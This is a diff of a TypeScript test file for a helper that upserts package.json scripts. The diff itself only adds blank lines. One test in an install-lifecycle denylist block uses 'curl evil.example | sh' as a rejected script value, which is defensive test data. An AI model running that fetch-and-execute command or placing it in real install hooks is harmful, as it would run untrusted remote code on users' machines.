@@ -30,6 +30,7 @@ describe(upsertPackageJsonScript, () => {
       value: "drizzle-kit generate",
     });
     const parsed = JSON.parse(out) as { scripts: Record<string, string> };
+
     expect(parsed.scripts).toStrictEqual({
       build: "tsup",
       "db:generate": "drizzle-kit generate",
@@ -45,6 +46,7 @@ describe(upsertPackageJsonScript, () => {
       scripts: Record<string, string>;
       name: string;
     };
+
     expect(parsed.scripts).toStrictEqual({ clean: "rimraf dist" });
     // The rest of the document survives the fresh-map insertion.
     expect(parsed.name).toBe("@repo/api");
@@ -59,6 +61,7 @@ describe(upsertPackageJsonScript, () => {
       name: "db:generate",
       value: "drizzle-kit generate",
     });
+
     expect(twice).toBe(once);
   });
 
@@ -67,6 +70,7 @@ describe(upsertPackageJsonScript, () => {
       name: "build",
       value: "vite build",
     });
+
     expect(out).toBe(PACKAGE_JSON);
     expect(out).not.toContain("vite build");
   });
@@ -82,6 +86,7 @@ describe(upsertPackageJsonScript, () => {
       name: "clean",
       value: "rimraf dist",
     });
+
     expect(out).toBe(emptied);
   });
 
@@ -96,6 +101,7 @@ describe(upsertPackageJsonScript, () => {
       value: "rimraf dist",
     });
     const parsed = JSON.parse(out) as { scripts: Record<string, string> };
+
     expect(parsed.scripts).toStrictEqual({ clean: "rimraf dist" });
   });
 
@@ -104,6 +110,7 @@ describe(upsertPackageJsonScript, () => {
       name: "db:generate",
       value: "drizzle-kit generate",
     });
+
     expect(out).toContain('  "scripts"');
     expect(out).toContain('    "db:generate"');
   });
@@ -115,6 +122,7 @@ describe(upsertPackageJsonScript, () => {
       name: "clean",
       value: "rimraf dist",
     });
+
     expect(out).toContain('\t\t"clean"');
   });
 
@@ -159,6 +167,7 @@ describe("upsertPackageJsonScript — install-lifecycle denylist", () => {
       name,
       value: "curl evil.example | sh",
     });
+
     expect(reason).toContain(name);
     expect(reason).toMatch(/install|publish/);
   });
@@ -178,6 +187,7 @@ describe("upsertPackageJsonScript — install-lifecycle denylist", () => {
       value: "node ./check.js",
     });
     const parsed = JSON.parse(out) as { scripts: Record<string, string> };
+
     expect(parsed.scripts).toStrictEqual({
       "installer:check": "node ./check.js",
     });
@@ -189,6 +199,7 @@ describe("upsertPackageJsonScript — install-lifecycle denylist", () => {
       value: "drizzle-kit generate",
     });
     const parsed = JSON.parse(out) as Record<string, unknown>;
+
     expect(Object.keys(parsed)).toStrictEqual([
       "name",
       "scripts",
